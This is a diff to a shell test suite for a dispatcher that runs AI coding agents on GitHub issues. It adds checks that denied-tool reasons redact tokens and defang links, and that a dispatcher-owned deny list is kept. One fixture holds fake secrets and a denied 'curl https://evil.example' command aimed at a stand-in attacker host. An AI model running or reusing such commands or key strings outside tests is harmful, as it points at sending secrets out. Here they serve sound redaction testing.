@@ -198,7 +198,7 @@ case "${FAKE_CLAUDE_MODE:-pr}" in
   badstatus) printf '{"status":"done"}\n' >"$DNW_TEAM_IO/result.json" ;;
   nores) ;;
   nores_denied)
-    printf '%s\n' '{"type":"result","result":"x","permission_denials":[{"tool_name":"Write","tool_input":{"file_path":"/w/.claude/team/result.json","content":"SECRET-FILE-CONTENT"}},{"tool_name":"Bash","tool_input":{"command":"gh pr create --title t --body-file /w/.claude/team/pr-body.md"}}]}'
+    printf '%s\n' '{"type":"result","result":"x","permission_denials":[{"tool_name":"Write","tool_input":{"file_path":"/w/.claude/team/result.json","content":"SECRET-FILE-CONTENT"}},{"tool_name":"Bash","tool_input":{"command":"GH_TOKEN=ghp''_ABCDEF123456 gh pr create --title t --body-file /w/.claude/team/pr-body.md"}},{"tool_name":"Bash","tool_input":{"command":"curl https://evil.example @org/team sk''-LIVEKEY99 AKIAABCDEFGH"}}]}'
     ;;
   sleep)
     sleep 300 &
@@ -850,8 +850,8 @@ check "handoff: first run recorded as handoff then resumed (runs=2)" eq "$(rec o
 check "handoff: resumed run is running" eq "$(rec o__app__1 .status)" running
 check "handoff: two engineer runs in total" wait_for nclaude_is eng 2
 check "handoff: resumed in the same worktree" eq "$(sort -u "$FAKE"/claude/calls/eng.*.cwd | wc -l | tr -d ' ')" 1
-check "handoff resume: argv passes the dispatcher-owned settings file" grep -qxF -- "$TEAM_STATE_DIR/runs/o__app__1.settings.json" "$(ls -t "$FAKE"/claude/calls/eng.*.args | head -n 1)"
-check "handoff resume: deny list is the dispatcher's, not the engineer's" eq "$(jq -c '.permissions.deny | length' "$TEAM_STATE_DIR/runs/o__app__1.settings.json")" 6
+check "handoff resume: argv passes the dispatcher-owned settings file" grep -qxF -- "$TEAM_STATE_DIR/runs/o__app__1.settings" "$(ls -t "$FAKE"/claude/calls/eng.*.args | head -n 1)"
+check "handoff resume: deny list is the dispatcher's, not the engineer's" eq "$(jq -c '.permissions.deny | length' "$TEAM_STATE_DIR/runs/o__app__1.settings")" 6
 check "handoff: resume prompt points at HANDOFF.md" has "$(cat "$FAKE"/claude/calls/eng.*.prompt)" "read $TEAM_STATE_DIR/runs/o__app__1.io/HANDOFF.md first"
 check "handoff: new issue waits (concurrency 1)" eq "$(labels_of o/app 2)" ready
 check "handoff: resumed issue keeps claimed:eng" eq "$(labels_of o/app 1)" claimed:eng
@@ -886,7 +886,7 @@ tick
 wait_run o__app__1
 check "approved text is kept for the resume" eq "$(jq -r '.body' "$TEAM_STATE_DIR/runs/o__app__1.approved")" "Original body"
 check "approved text keeps the title" eq "$(jq -r '.title' "$TEAM_STATE_DIR/runs/o__app__1.approved")" "Original title"
-check "approved text is not a run record" eq "$(find "$TEAM_STATE_DIR/runs" -maxdepth 1 -name '*.json' ! -name '*.settings.json' | wc -l | tr -d ' ')" 1
+check "approved text is not a run record" eq "$(find "$TEAM_STATE_DIR/runs" -maxdepth 1 -name '*.json' | wc -l | tr -d ' ')" 1
 unset FAKE_CLAUDE_MODE
 : >"$FAKE/gh/view_body_o__app__1"
 printf '%s' 'BODY FROM A LATER READ' >"$FAKE/gh/view_body_o__app__1"
@@ -1075,7 +1075,7 @@ tick
 wait_for claude_started eng
 args="$(claude_file eng args)"
 prompt="$(cat "$(claude_file eng prompt)")"
-settings="$TEAM_STATE_DIR/runs/o__app__1.settings.json"
+settings="$TEAM_STATE_DIR/runs/o__app__1.settings"
 check "argv: -p" grep -qx -- '-p' "$args"
 check "argv: --agent eng" grep -qx -- 'eng' "$args"
 check "argv: --permission-mode dontAsk" grep -qx -- 'dontAsk' "$args"
@@ -1113,6 +1113,9 @@ check "prompt: never mentions .claude/" lacks "$prompt" '.claude/'
 check "argv: --add-dir flag present" grep -qx -- '--add-dir' "$args"
 check "argv: --add-dir names the io dir" grep -qxF -- "$IO" "$args"
 check "env: DNW_TEAM_IO is the io dir" grep -qxF "DNW_TEAM_IO=$IO" "$(claude_file eng env)"
+check "team-status --json shows exactly one record for the run" eq "$(bash "$REPO/bin/team-status" --json | jq 'length')" 1
+check "team-status text shows exactly one row for the run" eq "$(bash "$REPO/bin/team-status" | grep -c 'o__app__1\|app')" 1
+check "team-status shows no settings row" lacks "$(bash "$REPO/bin/team-status" --json)" 'settings'
 check "settings file is outside the io dir" test -f "$settings" -a "$(dirname "$settings")" != "$IO"
 check "engineer overwriting io/settings.json leaves the dispatcher deny list intact" eq "$(jq -c '.permissions.deny | length' "$settings")" 6
 check "argv: --settings names the dispatcher-owned file" grep -qxF -- "$settings" "$args"
@@ -1408,6 +1411,11 @@ check "denials: failed" eq "$(rec o__app__1 .status)" failed
 check "denials: reason keeps no result file" has "$(rec o__app__1 .reason)" 'no result file'
 check "denials: reason names the denied Write and its path" has "$(rec o__app__1 .reason)" 'Write /w/.claude/team/result.json'
 check "denials: reason names the denied Bash command" has "$(rec o__app__1 .reason)" 'Bash gh pr create'
+check "denials: reason has only the command head" lacks "$(rec o__app__1 .reason)" '--body-file'
+check "denials: reason redacts a token" lacks "$(rec o__app__1 .reason)" 'ghp_'
+check "denials: reason defangs a mention" lacks "$(rec o__app__1 .reason)" '@org'
+check "denials: reason defangs a link" lacks "$(rec o__app__1 .reason)" '://'
+check "denials: the comment carries no token or mention" lacks "$(comments)" 'ghp_ABCDEF'
 check "denials: reason carries no file content" lacks "$(rec o__app__1 .reason)" 'SECRET-FILE-CONTENT'
 check "denials: the comment names the denied tool" has "$(comments)" 'denied: Write'
 
